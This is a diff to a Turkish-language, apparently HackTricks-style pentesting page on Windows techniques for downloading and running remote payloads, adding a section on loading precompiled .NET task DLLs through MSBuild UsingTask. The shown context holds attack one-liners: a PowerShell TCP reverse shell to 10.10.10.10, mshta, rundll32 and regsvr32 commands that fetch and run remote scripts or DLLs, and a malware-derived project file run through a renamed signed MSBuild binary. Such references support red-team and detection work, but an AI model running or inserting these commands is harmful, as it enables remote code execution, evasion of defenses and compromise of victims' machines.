@@ -112,7 +112,7 @@ Diske yazılan yük: **HAYIR** (_en azından procmon kullanarak bulabildiğim bi
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-Ağ çağrısını gerçekleştiren süreç: **svchost.exe**\
+Ağ çağrısı yapan işlem: **svchost.exe**\
 Diske yazılan yük: **WebDAV istemcisi yerel önbelleği**.<sup>[[5]](#references)</sup>
 
 **Tek satır:**
@@ -125,7 +125,7 @@ $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $c
 
 ## Mshta
 
-- [Burada](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Buradan](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 mshta vbscript:Close(Execute("GetObject(""script:http://webserver/payload.sct"")"))
@@ -205,7 +205,7 @@ Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given
 
 [**DLL merhaba dünya örneği**](https://github.com/carterjones/hello-world-dll)
 
-- [Burada](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Buradan](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 rundll32 \\webdavserver\folder\payload.dll,entrypoint
@@ -242,7 +242,7 @@ rundll32.exe javascript:"\..\mshtml, RunHTMLApplication ";x=new%20ActiveXObject(
 
 ## Regsvr32
 
-- [Burada](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Buradan](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
@@ -422,6 +422,32 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 Kötü amaçlı bir C# projesi, herhangi biri açıkça `MSBuild.exe`'yi çağırmadan veya projeyi derlemeden önce, Visual Studio'da açıldığında bir [MSBuild tasarım zamanı hedefini çalıştırabilir](../../desktop-application-security/visual-studio-project-msbuild-execution.md).<sup>[[28]](#references)</sup>
 
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Önceden derlenmiş .NET görevleri
+
+Projeye satır içi C# eklemek yerine, **önceden derlenmiş bir görev DLL'sini** `UsingTask` ile kaydedin.<sup>[[29]](#references)</sup> Başvurulan sınıfın `Microsoft.Build.Framework.ITask` uygulaması gerekir; bunun yaygın bir yolu, `Microsoft.Build.Utilities.Task` sınıfından türetmek ve `Execute()` metodunu geçersiz kılmaktır. Herhangi bir .NET DLL'si yeterli değildir.<sup>[[30]](#references)</sup>
+
+Netskope, kullanıcı tarafından yazılabilir bir dizinde yeniden adlandırılmış, Microsoft imzalı bir .NET Framework MSBuild yürütülebilir dosyası (`NovosUpdater.exe`) ve görev DLL'siyle birlikte aşağıdaki proje dosyasını (`NovosUpdater.csproj`) belgeledi. Hedef, satır içi bir `CodeTaskFactory` gövdesi olmadan DLL destekli görevi çağırır.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+Belgelenen çağrı, yeniden adlandırılmış MSBuild yürütülebilir dosyasını kullanır:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Derleme yükleme:** göreli bir `AssemblyFile`, `UsingTask` bildirimini içeren proje veya targets dosyasının dizinine göre çözümlenir; **kabuk tarafından kullanılan geçerli dizine göre değil**. Yalnızca kaydetmek, derlemeyi yüklemez. MSBuild, görevi ilk kez kullandığında derlemeyi yükler.<sup>[[29]](#references)</sup>
+
+**Çalışma zamanı ve mimari:** `Runtime="CLR4"`, .NET Framework MSBuild gerektirir. `dotnet build` tarafından kullanılan .NET MSBuild sürümü, `CLR4` görevlerini çalıştıramaz. Çalışan altyapı istenen çalışma zamanı veya mimariyi karşılamıyorsa MSBuild, görevi işlem içinde çalıştırmak yerine ayrı bir görev ana bilgisayarı süreci kullanabilir.<sup>[[29]](#references)</sup>
+
 ## **CSC**
 
 Kurbanın makinesinde C# kodu derleyin.<sup>[[17]](#references)[[18]](#references)</sup>
@@ -585,5 +611,8 @@ WinPWN](https://github.com/SecureThisShit/WinPwn) Bazı saldırı amaçlı PS mo
 - [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [Çoklu oluşturma aracısı | İmparatorluk Vikisi](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - Blinder Tünel Kampanyası Irak Altyapısını Hedef Alıyor](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - UsingTask öğesi (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - MSBuild için görev yazma](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - PavinLoader'ın Yeni Zincirinin İçinde](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
